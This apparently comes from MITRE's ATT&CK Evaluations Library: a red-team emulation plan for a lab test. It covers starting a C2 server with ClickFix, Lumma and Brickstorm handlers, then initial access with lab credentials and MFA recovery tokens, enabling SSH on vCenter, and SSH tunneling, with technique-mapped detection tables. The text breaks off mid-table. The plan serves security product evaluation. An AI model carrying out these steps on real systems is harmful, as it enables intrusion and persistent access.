@@ -1,0 +1,1191 @@
+<!DOCTYPE html>
+<html lang="en" class="h-full">
+<head>
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-ST8G6EL3M2"></script>
+    <script data-cfasync="false">window.dataLayer = window.dataLayer || [];function gtag(){dataLayer.push(arguments);}gtag('js', new Date());gtag('config', 'G-ST8G6EL3M2');</script>
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width,initial-scale=1">
+    <meta name="color-scheme" content="light dark">
+    <meta name="turbo-root" content="/ael">
+    <meta name="turbo-cache-control" content="no-cache" data-turbo-track="reload" data-track-token="4.6.0.850146104165">
+
+    <!-- See retype.com -->
+    <meta name="generator" content="Retype 4.6.0">
+
+    <!-- Primary Meta Tags -->
+    <title>Protections Test 4 Scenario</title>
+    <meta name="title" content="Protections Test 4 Scenario">
+    <meta name="description" content="☣️ Initiate an RDP session to the Kali attack host trex (75.2.0.70)">
+
+    <!-- Canonical -->
+    <link rel="canonical" href="https://attackevals.github.io/ael/enterprise/armory_castle/emulation_plan/protections_test_4_scenario/">
+    <link rel="sitemap" type="application/xml" title="Sitemap" href="https://attackevals.github.io/ael/sitemap.xml">
+
+    <!-- Open Graph -->
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://attackevals.github.io/ael/enterprise/armory_castle/emulation_plan/protections_test_4_scenario/">
+    <meta property="og:title" content="Protections Test 4 Scenario">
+    <meta property="og:description" content="☣️ Initiate an RDP session to the Kali attack host trex (75.2.0.70)">
+    <meta property="og:site_name" content="ATTACK Evaluation Library">
+    <meta property="og:locale" content="en_US">
+
+    <!-- Twitter -->
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:url" content="https://attackevals.github.io/ael/enterprise/armory_castle/emulation_plan/protections_test_4_scenario/">
+    <meta name="twitter:title" content="Protections Test 4 Scenario">
+    <meta name="twitter:description" content="☣️ Initiate an RDP session to the Kali attack host trex (75.2.0.70)">
+
+    <!-- Alternate Markdown -->
+    <link rel="alternate" type="text/markdown" href="https://attackevals.github.io/ael/enterprise/armory_castle/emulation_plan/protections_test_4_scenario.md">
+
+    <script data-cfasync="false">(function(){var cl=document.documentElement.classList,ls=localStorage.getItem("retype_scheme"),hd=cl.contains("dark"),hl=cl.contains("light"),wm=window.matchMedia&&window.matchMedia("(prefers-color-scheme: dark)").matches;if(ls==="dark"||(!ls&&wm&&!hd&&!hl)){cl.remove("light");cl.add("dark")}else if(ls==="light"||(!ls&&!wm&&!hd&&!hl)){cl.remove("dark");cl.add("light")}})();</script>
+
+    <link id="retype-favicon" rel="icon" href="../../../../favicon.png" />
+    <link href="../../../../resources/css/retype.css?v=4.6.0.850146104165" rel="stylesheet">
+
+    <script data-cfasync="false" src="../../../../resources/js/config.js?v=4.6.0.850146104165" data-turbo-eval="false" defer></script>
+    <script data-cfasync="false" src="../../../../resources/js/retype.js?v=4.6.0" data-turbo-eval="false" defer></script>
+    <script id="lunr-js" data-cfasync="false" src="../../../../resources/js/lunr.js?v=4.6.0.850146104165" data-turbo-eval="false" defer></script>
+    <script id="prism-js" data-cfasync="false" src="../../../../resources/js/prism.js?v=4.6.0.850146104165" defer></script>
+</head>
+<body>
+    <div id="retype-app" class="relative text-base antialiased text-base-text bg-base-bg font-body">
+    <div class="absolute bottom-0 left-0" style="top: 5rem; right: 50%"></div>
+
+    <header id="retype-header" class="sticky top-0 z-30 flex w-full h-16 bg-header-bg border-b border-header-border md:h-20">
+        <div class="container relative flex items-center justify-between pr-6 grow md:justify-start">
+            <!-- Mobile menu button skeleton -->
+            <button v-cloak class="skeleton retype-mobile-menu-button flex items-center justify-center shrink-0 overflow-hidden dark:text-white focus:outline-hidden rounded-full w-10 h-10 ml-3.5 md:hidden"><svg xmlns="http://www.w3.org/2000/svg" class="mb-px shrink-0" width="24" height="24" viewBox="0 0 24 24" role="presentation" style="margin-bottom: 0px;"><g fill="currentColor"><path d="M2 4h20v2H2zM2 11h20v2H2zM2 18h20v2H2z"></path></g></svg></button>
+            <div v-cloak id="retype-sidebar-left-toggle-button"></div>
+    
+            <!-- Logo -->
+            <div class="flex items-center justify-between h-full py-2 md:w-75">
+                <div class="flex items-center px-2 md:px-6">
+                    <a id="retype-branding-logo" href="https://attackevals.github.io/ael/" class="flex items-center leading-snug text-xl">
+                        <span class="w-10 mr-2 grow-0 shrink-0 overflow-hidden">
+                            <img class="max-h-10 md:inline-block" src="../../../../images/attackevals-logo.png" alt="" width="40" height="40">
+                        </span>
+                        <span class="dark:text-white font-bold line-clamp-1 md:line-clamp-2">ATTACK Evaluation Library</span>
+                    </a>
+                </div>
+    
+                <span class="hidden h-8 border-r md:inline-block border-base-border"></span>
+            </div>
+    
+            <div class="flex justify-between md:grow">
+                <!-- Top Nav -->
+                <nav id="retype-header-nav" class="hidden md:flex">
+                    <ul class="flex flex-col mb-4 md:pl-16 md:mb-0 md:flex-row md:items-center">
+                        <li class="mr-6">
+                            <a class="py-2 md:mb-0 inline-flex items-center text-sm whitespace-nowrap transition-colors duration-200 ease-linear md:text-header-text font-header-text hover:text-header-text-hover" href="https://attackevals.mitre-engenuity.org">Attack Evaluations</a>
+                        </li>
+    
+                    </ul>
+                </nav>
+    
+                <div v-cloak class="flex justify-end grow">
+                    <div id="retype-mobile-search-button"></div>
+                    <doc-search-desktop></doc-search-desktop>
+    
+                    <doc-theme-switch class="lg:ml-2"></doc-theme-switch>
+                    <doc-history></doc-history>
+                </div>
+            </div>
+        </div>
+    </header>
+
+
+    <div id="retype-container" class="container relative flex bg-white">
+        <!-- Sidebar Skeleton -->
+        <div v-cloak class="fixed flex flex-col shrink-0 duration-300 ease-in-out bg-sidebar-left-bg border-sidebar-left-border sidebar top-20 w-75 border-r h-screen md:sticky transition-transform skeleton">
+        
+            <div class="flex items-center h-16 px-6">
+                <input id="retype-filter-input-mock" class="w-full h-10 pl-8 px-3 py-2 transition-colors duration-200 ease-linear bg-filter-bg border border-filter-border rounded-lg shadow-none md:text-sm hover:border-filter-border-hover focus:outline-hidden focus:border-filter-border-focus placeholder-filter-placeholder" type="text">
+            </div>
+        
+            <div class="pl-6 mt-1 mb-4">
+                <div class="w-32 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-48 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-40 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-32 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-48 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-40 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+            </div>
+        
+        </div>
+        
+        <!-- Sidebar component -->
+        <doc-sidebar v-cloak>
+            <template #sidebar-footer>
+                <div class="shrink-0 mt-auto border-t md:bg-transparent md:border-none dark:border-base-border">
+        
+                    <div class="py-3 px-6 md:hidden border-b dark:border-base-border">
+                        <nav>
+                            <ul class="flex flex-wrap justify-center items-center">
+                                <li class="mr-6">
+                                    <a class="block py-1 inline-flex items-center text-sm whitespace-nowrap transition-colors duration-200 ease-linear md:text-header-text font-header-text hover:text-header-text-hover" href="https://attackevals.mitre-engenuity.org">Attack Evaluations</a>
+                                </li>
+        
+                            </ul>
+                        </nav>
+                    </div>
+                </div>
+            </template>
+        </doc-sidebar>
+
+        <div class="grow min-w-0 bg-body-bg">
+            <!-- Render "toolbar" template here on api pages --><!-- Render page content -->
+<div class="flex">
+    <div id="retype-main" class="min-w-0 p-4 grow md:px-16">
+        <main class="relative pb-12 lg:pt-2">
+            <div class="relative retype-markdown" id="retype-content">
+                <!-- Rendered if sidebar right is enabled -->
+                <div id="retype-sidebar-right-toggle"></div>
+                <nav id="retype-breadcrumb" class="breadcrumb" aria-label="Breadcrumb">
+                    <ol role="list">
+                        <li class="pr-4">
+                            <a href="../../../../" class="pr-4">
+                                ATT&amp;​CK Evaluations Library
+                            </a>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <span class="pr-4">
+                                Enterprise
+                            </span>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <a href="../../../../enterprise/armory_castle/" class="pr-4">
+                                ARMORY CASTLE
+                            </a>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <a href="../../../../enterprise/armory_castle/emulation_plan/" class="pr-4">
+                                ARMORY CASTLE Emulation Plans
+                            </a>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <a href="../../../../enterprise/armory_castle/emulation_plan/protections_test_4_scenario/" class="pr-4">
+                                Protections Test 4 Scenario
+                            </a>
+                        </li>
+                    </ol>
+                </nav>
+
+                <doc-page-actions></doc-page-actions>
+
+                <!-- Page content  -->
+<h1 id="protections-test-4-scenario">Protections Test 4 Scenario</h1>
+<h2 id="setup">Setup</h2>
+<h3 id="procedures">Procedures</h3>
+<ul>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Initiate an RDP session to the Kali attack host <code translate="no" v-pre>trex (75.2.0.70)</code></p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | 75.2.0.70 | op1 | Atrocious-Cathedral">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>75.2.0.70</td>
+<td>op1</td>
+<td>Atrocious-Cathedral</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> If the C2 server is not currently running, open a bash terminal and run the
+following command to start the C2 server.</p>
+<retype-table copy-text="| Password
+  |  -
+  | Atrocious-Cathedral">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Atrocious-Cathedral</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /opt/kalidev/clickfix_qilin/Resources/controlServer
+sudo chmod +x controlServer
+sudo ./controlServer -c config/protections.yml</code></pre>
+</doc-codeblock></div>
+<ul>
+<li>
+<p><em><strong>Expected Output</strong></em></p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-none"><code v-pre class="language-none">...
+   [INFO] 2026/07/07 13:06:54 Starting C2 handlers
+   [INFO] 2026/07/07 13:06:54 [CLICKFIX] Starting clickfix Handler to listen on 75.2.0.70:8001
+   [INFO] 2026/07/07 13:06:54 [CLICKFIX] Configured to use HTTP
+[SUCCESS] 2026/07/07 13:06:54 Started handler clickfix
+   [INFO] 2026/07/07 13:06:54 [LUMMA] Starting lumma Handler to listen on 75.2.0.70:8003
+   [INFO] 2026/07/07 13:06:54 [LUMMA] Configured to use HTTPS
+   [INFO] 2026/07/07 13:06:54 [LUMMA] lumma HTTPS cert: config/limu_prot.pem.
+   [INFO] 2026/07/07 13:06:54 [LUMMA] lumma HTTPS key: config/limu_prot.key
+[SUCCESS] 2026/07/07 13:06:54 Started handler lumma
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] Serving files from /opt/kalidev/clickfix_qilin/Resources/payloads at URL prefix /files
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] Starting Simple File Server on endpoint 75.2.0.70:8002
+   [INFO] 2026/07/07 13:06:54 Configured Simple File Server to use HTTPS
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] simplefileserver HTTPS cert: config/sfs_prot.pem.
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] simplefileserver HTTPS key: config/sfs_prot.key
+[SUCCESS] 2026/07/07 13:06:54 Started handler simplefileserver
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] Starting brickstorm Handler to listen on 75.2.0.70:8005
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] Configured to use HTTPS / WSS
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] brickstorm HTTPS cert: config/indo_prot.pem.
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] brickstorm HTTPS key: config/indo_prot.key
+[SUCCESS] 2026/07/07 13:06:54 Started handler brickstorm
+   [INFO] 2026/07/07 13:06:54 Initializing REST API server without database
+   [INFO] 2026/07/07 13:06:54 Waiting for connections</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Close any open firefox windows. Open a new bash terminal tab and run the
+following command to open Firefox via proxy</p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">proxychains4 -f /etc/proxy-prot-test-4.conf firefox</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+<h2 id="step-1---initial-access-and-lateral-movement">Step 1 - Initial Access and Lateral Movement</h2>
+<h3 id="voice-track">Voice Track</h3>
+<p>The adversary logs into the victim environment SSO using previously compromised
+credentials and backup MFA tokens (whitecarded). Once in the SSO environment,
+the adversary logs into the Linux workstation <code translate="no" v-pre>gigano (10.23.4.104)</code> via
+Guacamole and browses to the VAMI management portal, logging in with additional
+previously compromised credentials (whitecarded). Once in VAMI, the adversary
+enables SSH for the vCenter server appliance VM. The adversary then SSHes into
+the Linux EC2 vCenter host <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> and the
+vCenter server appliance VM and establishes an SSH tunnel between the two for
+future ingress tool transfer.</p>
+<h3 id="procedures-1">Procedures</h3>
+<ul>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In your Kali Firefox browser, browse to <code translate="no" v-pre>https://sso.islasorna.org/</code> and log
+in using the below domain user credentials</p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | https://sso.islasorna.org/ | pludlow | Pathway-Cliffside">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="https://sso.islasorna.org/" class="outbound" target="_blank"><span>https://sso.islasorna.org/</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+<td>pludlow</td>
+<td>Pathway-Cliffside</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> When prompted for an MFA token, select <code translate="no" v-pre>Select another authentication method</code>, then select <code translate="no" v-pre>Recovery keys</code>. Copy the first MFA token from the backup
+tokens for <code translate="no" v-pre>pludlow</code> obtained from the protections tests preflight checks for
+the <code translate="no" v-pre>pludlow</code> user at <code translate="no" v-pre>/home/op1/pludlow_tokens.txt</code> in Kali. Paste the code in
+the SSO login screen and press enter to log in.</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> From the SSO dashboard, open the Guacamole application in a new tab and
+select the Linux workstation <code translate="no" v-pre>gigano</code> to connect to it. When prompted, provide
+the following credentials.</p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | gigano | pludlow | Pathway-Cliffside">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>gigano</td>
+<td>pludlow</td>
+<td>Pathway-Cliffside</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In the RDP session to the Linux workstation, open Firefox by going to
+Applications &gt; Internet &gt; Firefox Web Browser, and browse to
+<code translate="no" v-pre>https://vcenter.islasorna.org:5480</code>. Advance through any security warnings and
+log in using the below credentials</p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | https://vcenter.islasorna.org:5480 | root | ATT&amp;CKevals1">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="https://vcenter.islasorna.org:5480" class="outbound" target="_blank"><span>https://vcenter.islasorna.org:5480</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+<td>root</td>
+<td>ATT&amp;CKevals1</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In the VAMI interface, navigate to the <code translate="no" v-pre>Access</code> tab in the left hand menu.
+Ensure SSH Login is not currently activated. Click <code translate="no" v-pre>edit</code> and toggle the switch
+to activate it. Press OK to save the change.</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In your RDP session to the Linux workstation, open the terminal application
+and run the following command to SSH to the Linux EC2 vCenter host <code translate="no" v-pre>bronto</code> and
+create an SSH tunnel between the EC2 host port 8022 and the vCenter server
+appliance port 22.</p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | `10.23.3.102` | pludlow | Pathway-Cliffside">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code translate="no" v-pre>10.23.3.102</code></td>
+<td>pludlow</td>
+<td>Pathway-Cliffside</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">ssh -L 8022:192.168.122.66:22 pludlow@10.23.3.102</code></pre>
+</doc-codeblock></div>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In your SSH session to the Linux EC2 vCenter host, run the following command
+to SSH to the vCenter server appliance VM</p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | `192.168.122.66` | root | ATT&amp;CKevals1">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code translate="no" v-pre>192.168.122.66</code></td>
+<td>root</td>
+<td>ATT&amp;CKevals1</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">ssh root@192.168.122.66</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+<h3 id="reference-tables">Reference Tables</h3>
+<retype-table copy-text="| Tactic | Technique ID | Technique Name | Platform | Detection Criteria | Category | Stage | Red Team Activity | Hosts | Users | Source Code Links | Relevant CTI Reports
+|  - | - | - | - | - | - | - | - | - | - | - | -
+| Initial Access | T1133 | External Remote Services | Linux | Adversary authenticates to victim SSO as `pludlow` | Critical | Early | Adversary logs into victim SSO as `pludlow` | sabertooth (10.23.2.101) | pludlow | - | -
+| Initial Access | T1078.002 | Valid Accounts: Domain Accounts | Linux | Adversary authenticates to victim SSO as `pludlow` | Critical | Early | Adversary authenticates to victim SSO using legitimate credentials for `pludlow` | sabertooth (10.23.2.101) | pludlow | - | [2], [4]
+| Initial Access | T1078.002 | Valid Accounts: Domain Accounts | Linux | `pludlow` logs into `gigano (10.23.4.104)` | Critical | Early | Adversary logs into victim workstation as `pludlow` | gigano (10.23.4.104) | pludlow | - | [2], [4]
+| Initial Access | T1021.001 | Remote Services: Remote Desktop Protocol | Linux | `pludlow` logs into `gigano (10.23.4.104)` over RDP | Critical | Early | Adversary RDPs into victim workstation as `pludlow` | gigano (10.23.4.104), diplo (10.23.2.103) | pludlow | - | [4]
+| Initial Access | T1078.003 | Valid Accounts: Local Accounts | Linux | Adversary authenticates to VAMI as `root` | Critical | Early | Adversary authenticates to VAMI using legitimate credentials for `root` | vcenter.islasorna.org (192.168.122.66) | root | - | [2], [4]
+| Lateral Movement | T1021.004 | Remote Services: SSH | Linux | Adversary enables SSH on `vcenter.islasorna.org (192.168.122.66)` | Critical | Early | Adversary enables SSH on the vCenter server appliance | vcenter.islasorna.org (192.168.122.66) | root | - | [4]
+| Lateral Movement | T1021.004 | Remote Services: SSH | Linux | Adversary connects to `bronto (10.23.3.102)` over SSH | Critical | Early | Adversary SSHes to `bronto (10.23.3.102)` | bronto (10.23.3.102), gigano (10.23.4.104) | pludlow | - | [2], [4]
+| Execution | T1059.004 | Command and Scripting Interpreter: Unix Shell | Linux | `pludlow` Executes bash commands | Medium | Early | Adversary executes bash commands | gigano (10.23.4.104) | pludlow | - | -
+| Initial Access | T1078.003 | Valid Accounts: Local Accounts | Linux | Adversary SSHes into `bronto (10.23.3.102)` as `pludlow` | High | Early | Adversary SSHes into `bronto (10.23.3.102)` as `pludlow` | bronto (10.23.3.102) | pludlow | - | [3], [4]
+| Command and Control | T1572 | Protocol Tunneling | Linux | SSH tunnel established between attacker machine port 8022 and `vcenter.islasorna.org (192.168.122.66)` port 22, through the vCenter EC2 host `bronto (10.23.3.102)`. | High | Early | Adversary creates an SSH tunnel between attacker machine port 8022 and `vcenter.islasorna.org (192.168.122.66)` port 22, through the vCenter EC2 host `bronto (10.23.3.102)` | bronto (10.23.3.102), vcenter.islasorna.org (192.168.122.66) | pludlow | - | [2]
+| Lateral Movement | T1021.004 | Remote Services: SSH | Linux | Adversary connects to `vcenter.islasorna.org (192.168.122.66)` over SSH from `bronto (10.23.3.102)` | Critical | Early | Adversary SSHes to `vcenter.islasorna.org (192.168.122.66)` | bronto (10.23.3.102), vcenter.islasorna.org (192.168.122.66) | root | - | [3], [4]
+| Initial Access | T1078.003 | Valid Accounts: Local Accounts | Linux | Adversary SSHes into `vcenter.islasorna.org (192.168.122.66)` as `root`, from `bronto (10.23.3.102)` | High | Early | Adversary SSHes into `vcenter.islasorna.org (192.168.122.66)` as `root` | vcenter.islasorna.org (192.168.122.66) | root | - | [3], [4]">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Tactic</th>
+<th>Technique ID</th>
+<th>Technique Name</th>
+<th>Platform</th>
+<th>Detection Criteria</th>
+<th>Category</th>
+<th>Stage</th>
+<th>Red Team Activity</th>
+<th>Hosts</th>
+<th>Users</th>
+<th>Source Code Links</th>
+<th>Relevant CTI Reports</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Initial Access</td>
+<td>T1133</td>
+<td>External Remote Services</td>
+<td>Linux</td>
+<td>Adversary authenticates to victim SSO as <code translate="no" v-pre>pludlow</code></td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary logs into victim SSO as <code translate="no" v-pre>pludlow</code></td>
+<td>sabertooth (10.23.2.101)</td>
+<td>pludlow</td>
+<td>-</td>
+<td>-</td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>T1078.002</td>
+<td>Valid Accounts: Domain Accounts</td>
+<td>Linux</td>
+<td>Adversary authenticates to victim SSO as <code translate="no" v-pre>pludlow</code></td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary authenticates to victim SSO using legitimate credentials for <code translate="no" v-pre>pludlow</code></td>
+<td>sabertooth (10.23.2.101)</td>
+<td>pludlow</td>
+<td>-</td>
+<td><a href="https://www.crowdstrike.com/en-us/blog/warp-panda-cloud-threats/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>T1078.002</td>
+<td>Valid Accounts: Domain Accounts</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>pludlow</code> logs into <code translate="no" v-pre>gigano (10.23.4.104)</code></td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary logs into victim workstation as <code translate="no" v-pre>pludlow</code></td>
+<td>gigano (10.23.4.104)</td>
+<td>pludlow</td>
+<td>-</td>
